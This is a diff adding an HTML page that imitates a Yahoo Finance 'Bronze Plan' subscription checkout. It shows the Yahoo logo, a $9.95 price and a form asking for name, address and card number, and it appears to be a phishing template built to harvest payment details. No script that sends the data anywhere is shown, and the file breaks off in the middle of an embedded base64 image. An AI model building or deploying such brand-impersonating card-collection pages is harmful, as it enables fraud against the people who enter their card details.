@@ -1,0 +1,835 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Yahoo Finance Bronze Plan</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+        }
+
+        body {
+            font-family: 'Helvetica Neue', Arial, sans-serif;
+            background: linear-gradient(135deg, #f5f7fa 0%, #e4e7eb 100%);
+            color: #333;
+            line-height: 1.6;
+            padding: 20px;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 500px;
+            margin: 20px auto;
+            background: #fff;
+            border-radius: 12px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.12);
+            overflow: hidden;
+        }
+
+        header {
+            background: linear-gradient(to right, #6001d2 0%, #3d00a3 100%);
+            padding: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+
+        .logo {
+            height: 40px;
+            width: auto;
+            filter: brightness(0) invert(1);
+        }
+
+        .secure-badge {
+            position: absolute;
+            right: 20px;
+            top: 20px;
+            background: rgba(255,255,255,0.2);
+            padding: 6px 12px;
+            border-radius: 20px;
+            font-size: 13px;
+            color: white;
+            display: flex;
+            align-items: center;
+            gap: 5px;
+        }
+
+        .plan-details {
+            padding: 25px 30px;
+            background: #f9f9f9;
+            border-bottom: 1px solid #eee;
+        }
+
+        .plan-name {
+            font-size: 24px;
+            font-weight: 700;
+            color: #1d1d1f;
+            margin-bottom: 5px;
+            text-align: center;
+        }
+
+        .plan-price {
+            font-size: 32px;
+            font-weight: 700;
+            color: #6001d2;
+            text-align: center;
+            margin-bottom: 15px;
+        }
+
+        .price-subtext {
+            text-align: center;
+            font-size: 16px;
+            color: #666;
+            margin-bottom: 20px;
+        }
+
+        .plan-features {
+            background: white;
+            padding: 15px;
+            border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0,0,0,0.05);
+        }
+
+        .plan-features li {
+            margin-bottom: 10px;
+            padding-left: 25px;
+            position: relative;
+            font-size: 15px;
+        }
+
+        .plan-features li:before {
+            content: "✓";
+            position: absolute;
+            left: 0;
+            color: #6001d2;
+            font-weight: bold;
+        }
+
+        .form-section {
+            padding: 30px;
+        }
+
+        .section-title {
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 20px;
+            color: #333;
+            position: relative;
+            padding-bottom: 10px;
+        }
+
+        .section-title:after {
+            content: '';
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            width: 40px;
+            height: 3px;
+            background: #6001d2;
+            border-radius: 3px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 500;
+            font-size: 14px;
+            color: #555;
+        }
+
+        input[type="text"],
+        input[type="email"],
+        input[type="tel"],
+        select {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            background: #fafafa;
+        }
+
+        input:focus, select:focus {
+            outline: none;
+            border-color: #6001d2;
+            box-shadow: 0 0 0 3px rgba(96, 1, 210, 0.1);
+            background: #fff;
+        }
+
+        .row {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 10px;
+        }
+
+        .col {
+            flex: 1;
+        }
+
+        .card-icons-container {
+            display: flex;
+            justify-content: center;
+            margin: 15px 0;
+            padding: 10px;
+            background: #f9f9f9;
+            border-radius: 8px;
+        }
+
+        .card-icons {
+            display: flex;
+            gap: 15px;
+            padding: 5px 10px;
+            background: white;
+            border-radius: 6px;
+            box-shadow: 0 2px 5px rgba(0,0,0,0.05);
+        }
+
+        .card-icon {
+            height: 24px;
+            width: auto;
+            opacity: 0.4;
+            transition: opacity 0.3s;
+        }
+
+        .card-icon.active {
+            opacity: 1;
+        }
+
+        .card-type {
+            display: none;
+            margin-top: 5px;
+            font-size: 14px;
+            color: #6001d2;
+            font-weight: 500;
+            text-align: center;
+        }
+
+        .button-group {
+            margin-top: 30px;
+        }
+
+        button.subscribe {
+            background: linear-gradient(to right, #6001d2 0%, #4d01a8 100%);
+            color: white;
+            padding: 16px 0;
+            width: 100%;
+            font-size: 17px;
+            font-weight: 600;
+            border-radius: 8px;
+            border: none;
+            cursor: pointer;
+            position: relative;
+            overflow: hidden;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 15px rgba(96, 1, 210, 0.2);
+        }
+
+        button.subscribe:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(96, 1, 210, 0.3);
+        }
+
+        .paypal-button {
+            background: linear-gradient(to right, #0070ba 0%, #005ea6 100%);
+            color: white;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            padding: 16px 0;
+            width: 100%;
+            font-size: 17px;
+            font-weight: 600;
+            border-radius: 8px;
+            border: none;
+            cursor: pointer;
+            margin-top: 15px;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 15px rgba(0, 112, 186, 0.2);
+        }
+
+        .paypal-button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(0, 112, 186, 0.3);
+        }
+
+        .legal-text {
+            font-size: 12px;
+            color: #777;
+            line-height: 1.6;
+            margin-top: 25px;
+            text-align: center;
+            border-top: 1px solid #eee;
+            padding-top: 20px;
+        }
+
+        .legal-text a {
+            color: #0057b7;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .legal-text a:hover {
+            text-decoration: underline;
+        }
+
+        .debit-note {
+            font-size: 14px;
+            color: #666;
+            text-align: center;
+            margin: 20px 0;
+            padding: 15px;
+            background: #f9f9f9;
+            border-radius: 8px;
+        }
+
+        .loading-spinner {
+            display: none;
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 24px;
+            height: 24px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: translate(-50%, -50%) rotate(360deg); }
+        }
+
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 15px;
+            margin-top: 20px;
+            padding: 20px 0;
+        }
+
+        .footer-links a {
+            color: #666;
+            font-size: 13px;
+            text-decoration: none;
+        }
+
+        .footer-links a:hover {
+            color: #6001d2;
+            text-decoration: underline;
+        }
+
+        .copyright {
+            text-align: center;
+            font-size: 13px;
+            color: #777;
+            margin-top: 10px;
+            padding-bottom: 20px;
+        }
+
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%) translateY(100px);
+            background: #4CAF50;
+            color: white;
+            padding: 15px 25px;
+            border-radius: 8px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.2);
+            opacity: 0;
+            transition: all 0.4s ease;
+            z-index: 1000;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+
+        .toast.show {
+            transform: translateX(-50%) translateY(0);
+            opacity: 1;
+        }
+
+        .toast.error {
+            background: #f44336;
+        }
+
+        @media screen and (max-width: 480px) {
+            .container {
+                margin: 10px auto;
+            }
+
+            .plan-details, .form-section {
+                padding: 20px;
+            }
+
+            .row {
+                flex-direction: column;
+                gap: 0;
+            }
+
+            .col {
+                width: 100%;
+            }
+
+            .plan-name {
+                font-size: 22px;
+            }
+
+            .plan-price {
+                font-size: 28px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <img src="https://o.aolcdn.com/membership/omp-static/images/yahoo/yahoo-fin-logo.svg" class="logo" alt="Yahoo Finance">
+            
+            </div>
+        </header>
+
+        <div class="plan-details">
+            <h1 class="plan-name">Yahoo Finance Bronze Plan</h1>
+            <div class="plan-price">$9.95</div>
+            <div class="price-subtext">Monthly subscription fee</div>
+
+            <ul class="plan-features">
+                <li>Real-time stock quotes and market data</li>
+                <li>Advanced charting tools</li>
+                <li>Customizable watchlists and portfolios</li>
+                <li>Financial news and analysis</li>
+                <li>Exclusive research reports</li>
+            </ul>
+        </div>
+
+        <div class="form-section">
+            <h3 class="section-title">Billing Information</h3>
+
+            <form id="paymentForm">
+                <div class="form-group">
+                    <label for="fullName">Full Name</label>
+                    <input type="text" id="fullName" name="fullName" required placeholder="John Smith">
+                </div>
+
+                <div class="form-group">
+                    <label for="address">Address</label>
+                    <input type="text" id="address" name="address" required placeholder="123 Main St">
+                </div>
+
+                <div class="form-group">
+                    <label for="address2">Apt/Unit (optional)</label>
+                    <input type="text" id="address2" name="address2" placeholder="Apt 4B">
+                </div>
+
+                <div class="row">
+                    <div class="col">
+                        <div class="form-group">
+                            <label for="zip">ZIP</label>
+                            <input type="tel" id="zip" name="zip" required placeholder="10001" maxlength="5">
+                        </div>
+                    </div>
+                    <div class="col">
+                        <div class="form-group">
+                            <label for="city">City</label>
+                            <input type="text" id="city" name="city" required placeholder="New York">
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="state">State</label>
+                    <select id="state" name="state" required>
+                        <option value="" disabled selected>Choose state</option>
+                        <option value="AL">Alabama</option>
+                        <option value="AK">Alaska</option>
+                        <option value="AZ">Arizona</option>
+                        <option value="AR">Arkansas</option>
+                        <option value="CA">California</option>
+                        <option value="CO">Colorado</option>
+                        <option value="CT">Connecticut</option>
+                        <option value="DE">Delaware</option>
+                        <option value="FL">Florida</option>
+                        <option value="GA">Georgia</option>
+                        <option value="HI">Hawaii</option>
+                        <option value="ID">Idaho</option>
+                        <option value="IL">Illinois</option>
+                        <option value="IN">Indiana</option>
+                        <option value="IA">Iowa</option>
+                        <option value="KS">Kansas</option>
+                        <option value="KY">Kentucky</option>
+                        <option value="LA">Louisiana</option>
+                        <option value="ME">Maine</option>
+                        <option value="MD">Maryland</option>
+                        <option value="MA">Massachusetts</option>
+                        <option value="MI">Michigan</option>
+                        <option value="MN">Minnesota</option>
+                        <option value="MS">Mississippi</option>
+                        <option value="MO">Missouri</option>
+                        <option value="MT">Montana</option>
+                        <option value="NE">Nebraska</option>
+                        <option value="NV">Nevada</option>
+                        <option value="NH">New Hampshire</option>
+                        <option value="NJ">New Jersey</option>
+                        <option value="NM">New Mexico</option>
+                        <option value="NY">New York</option>
+                        <option value="NC">North Carolina</option>
+                        <option value="ND">North Dakota</option>
+                        <option value="OH">Ohio</option>
+                        <option value="OK">Oklahoma</option>
+                        <option value="OR">Oregon</option>
+                        <option value="PA">Pennsylvania</option>
+                        <option value="RI">Rhode Island</option>
+                        <option value="SC">South Carolina</option>
+                        <option value="SD">South Dakota</option>
+                        <option value="TN">Tennessee</option>
+                        <option value="TX">Texas</option>
+                        <option value="UT">Utah</option>
+                        <option value="VT">Vermont</option>
+                        <option value="VA">Virginia</option>
+                        <option value="WA">Washington</option>
+                        <option value="WV">West Virginia</option>
+                        <option value="WI">Wisconsin</option>
+                        <option value="WY">Wyoming</option>
+                    </select>
+                </div>
+
+                <h3 class="section-title" style="margin-top: 30px;">Payment Details</h3>
+
+                <div class="form-group">
+                    <label for="cardNumber">Card number</label>
+                    <input type="tel" id="cardNumber" name="cardNumber" required placeholder="1234 5678 9012 3456" maxlength="19">
+                    <div id="cardType" class="card-type"></div>
+                </div>
+
+                <div class="card-icons-container">
+                    <div class="card-icons">
+                        <img src="data:image/png;base64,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" class="card-icon" id="visa">
+                        <img src="data:image/png;base64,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